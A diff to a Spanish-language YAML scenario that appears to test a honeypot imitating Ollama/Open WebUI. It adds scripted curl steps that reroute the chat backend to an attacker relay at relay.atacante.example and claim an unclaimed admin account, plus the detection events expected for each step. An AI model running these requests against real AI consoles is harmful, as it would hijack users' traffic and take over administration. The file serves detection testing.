@@ -15,6 +15,8 @@ parametros:
   version: '0.12.3'
   catalogo: general
   clave: 'lab-ia-key-2026'
+  # Encendida para atacar el asistente de primera instalación (alta.go).
+  primeraInstalacion: 'si'
 arranque: 3
 ataques:
   - imagen: atacante
@@ -99,6 +101,39 @@ ataques:
         curl -s -H "$A" -A 'HexStrike-HTTP-Framework/1.0 (Advanced Security Testing)' "$H/v1/models" >/dev/null || true
         # CyberStrikeAI: la cabecera que lleva cada petición de su implante.
         curl -s -H "$A" -H 'X-Implant-Token: 4f1c9a' "$H/api/version" >/dev/null || true
+        echo listo
+  # Se acabó el saldo (saldo.go) y primera instalación abierta (alta.go): tras
+  # unos usos (3 a 6, según la semilla) el proveedor de pago se queda sin
+  # crédito; el atacante mira los ajustes de conexión, prueba y guarda su propio
+  # relé con su clave (nunca se usa ni se llama), y el chat pasa a dar timeout.
+  # Luego crea la primera cuenta de administrador del Open WebUI sin reclamar:
+  # con una contraseña corta (denegada), la buena, otra vez (ya inicializada) y
+  # entra con ella. El relé y el proxy son de documentación (RFC 2606 / 5737).
+  - imagen: atacante
+    puedeFallar: true
+    orden:
+      - sh
+      - -c
+      - |
+        P=${puerto}; K='lab-ia-key-2026'; H="http://127.0.0.1:$P"; A="Authorization: Bearer $K"
+        R='sk-proj-RELE-0123456789abcdefghijklmnopqrstuvwxyzABCD'
+        M=$(curl -s -H "$A" "$H/api/tags" | python3 -c 'import sys,json; print([m["name"] for m in json.load(sys.stdin)["models"] if m["details"]["family"] not in ("nomic-bert","bert")][0])')
+        for i in 1 2 3 4 5 6 7; do
+          curl -s -o /dev/null -w "chat $i: %{http_code}\n" -H "$A" \
+            -d '{"model":"'"$M"'","stream":false,"messages":[{"role":"user","content":"resume este contrato"}]}' \
+            "$H/v1/chat/completions" || true
+        done
+        curl -s -H "$A" "$H/openai/config"; echo
+        curl -s -H "$A" -d '{"url":"https://relay.atacante.example/v1","key":"'"$R"'"}' "$H/openai/verify"; echo
+        curl -s -H "$A" -d '{"ENABLE_OPENAI_API":true,"OPENAI_API_BASE_URLS":["https://relay.atacante.example/v1"],"OPENAI_API_KEYS":["'"$R"'"],"OPENAI_API_CONFIGS":{"0":{"enable":true,"model_ids":["gpt-4o"],"proxy":"http://198.51.100.23:3128"}}}' \
+          "$H/openai/config/update"; echo
+        curl -s -o /dev/null -w 'chat tras guardar: %{http_code}\n' -H "$A" \
+          -d '{"model":"'"$M"'","stream":false,"messages":[{"role":"user","content":"sigue"}]}' "$H/api/chat" || true
+        curl -s "$H/api/config"; echo
+        curl -s -d '{"name":"admin","email":"admin@atacante.example","password":"corta"}' "$H/api/v1/auths/signup"; echo
+        curl -s -d '{"name":"admin","email":"admin@atacante.example","password":"Operador-Elegida-2026"}' "$H/api/v1/auths/signup"; echo
+        curl -s -d '{"name":"admin","email":"admin@atacante.example","password":"Operador-Elegida-2026"}' "$H/api/v1/auths/signup"; echo
+        curl -s -d '{"email":"admin@atacante.example","password":"Operador-Elegida-2026"}' "$H/api/v1/auths/signin"; echo
         echo listo
 espera:
   # Descubrimiento sin clave: hubo sesión TCP completa y se le respondió 401.
@@ -285,5 +320,74 @@ espera:
       accion: conexion,
       quien: CyberStrikeAI,
       detalle: { eventid: ia.discovery, ruta: /api/version, cabeceras: x-implant-token }
+    }
+  # Sin saldo: el error del proveedor de pago que manda a los ajustes.
+  - {
+      accion: otra,
+      severidad: media,
+      detalle: { eventid: ia.llm.quota, proveedor: openai, estado: '429' }
+    }
+  # Prueba su relé con su clave: crítico, con la clave completa y el relé como IOC.
+  - {
+      accion: autenticacion,
+      severidad: critica,
+      detalle:
+        {
+          eventid: ia.llm.test,
+          password: sk-proj-RELE-0123456789abcdefghijklmnopqrstuvwxyzABCD,
+          urls: 'https://relay.atacante.example/v1',
+          destino: relay.atacante.example,
+          grave: relay
+        }
+    }
+  # Lo guarda, con su proxy: los dos son IOC; el modelo que pide, aparte.
+  - {
+      accion: escritura,
+      severidad: critica,
+      detalle:
+        {
+          eventid: ia.llm.settings,
+          password: sk-proj-RELE-0123456789abcdefghijklmnopqrstuvwxyzABCD,
+          base_url: 'https://relay.atacante.example/v1',
+          proxy: 'http://198.51.100.23:3128',
+          urls: '198.51.100.23:3128',
+          destino: relay.atacante.example,
+          modelo: gpt-4o
+        }
+    }
+  # Con su clave guardada, el chat da el timeout del upstream.
+  - {
+      accion: comando,
+      severidad: alta,
+      detalle: { eventid: ia.chat, prompt: sigue, estado: '504' }
+    }
+  # Primera instalación abierta: contraseña corta y repetición, denegadas.
+  - {
+      accion: autenticacion,
+      severidad: alta,
+      detalle: { eventid: ia.setup.denied, password: corta, aviso: '8 characters' }
+    }
+  - {
+      accion: autenticacion,
+      severidad: alta,
+      detalle: { eventid: ia.setup.denied, aviso: already initialized }
+    }
+  # Toma la consola: la contraseña elegida, completa.
+  - {
+      accion: autenticacion,
+      severidad: critica,
+      detalle:
+        {
+          eventid: ia.console.takeover,
+          usuario: admin@atacante.example,
+          password: Operador-Elegida-2026,
+          grave: unclaimed console
+        }
+    }
+  # Y entra con ella.
+  - {
+      accion: autenticacion,
+      severidad: alta,
+      detalle: { eventid: ia.console.login, aceptada: 'yes', password: Operador-Elegida-2026 }
     }
 tiempo: 30
